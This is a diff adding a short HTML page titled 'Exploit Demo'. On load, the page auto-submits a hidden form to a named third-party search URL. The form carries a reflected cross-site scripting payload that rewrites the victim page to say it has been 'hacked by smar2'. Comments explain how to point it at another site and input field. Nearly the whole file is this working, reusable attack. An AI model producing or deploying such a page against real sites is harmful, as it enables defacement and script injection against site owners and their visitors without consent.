@@ -1,0 +1,14 @@
+<html>
+  <head>
+    <title>Exploit Demo</title>
+  </head>
+  <body onload="document.forms[0].submit()">
+    <h2>Redirecting...</h2>
+    <!-- Replace the action URL with the actual URL of the site you are testing -->
+    <form action="https://davidan.com/search" method="POST">
+      <!-- Change 'name' to the name of the input field where you typed the script -->
+      <input type="hidden" name="search_query" value="<script>document.body.innerHTML = '<h1>This has been hacked by smar2.</h1>';</script>">
+      <input type="submit" value="Click here if not redirected">
+    </form>
+  </body>
+</html>
